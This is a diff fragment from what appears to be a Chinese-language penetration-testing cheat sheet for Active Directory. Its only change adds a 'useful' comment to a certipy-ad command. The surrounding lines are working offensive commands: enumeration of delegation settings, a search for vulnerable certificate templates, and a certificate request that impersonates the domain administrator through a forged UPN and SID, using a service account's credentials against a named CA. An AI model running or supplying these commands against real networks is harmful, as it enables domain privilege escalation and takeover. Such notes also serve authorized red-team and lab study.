@@ -2163,7 +2163,7 @@ Get-DomainComputer | select dnshostname,msds-allowedtodelegateto
 
 certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP
 certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable
-certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable -stdout
+certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable -stdout   ## 实用
 
 # 请求证书 
 certipy-ad req -u 'svc_ca@WELCOME.local' -p 'newP@ssword2022' -dc-ip '10.0.30.53' -target 'DC01.WELCOME.LOCAL' -ca 'WELCOME-CA' -template 'Welcome-Template' -upn 'administrator@WELCOME.local' -sid 'S-1-5-21-141921413-1529318470-1830575104-500'
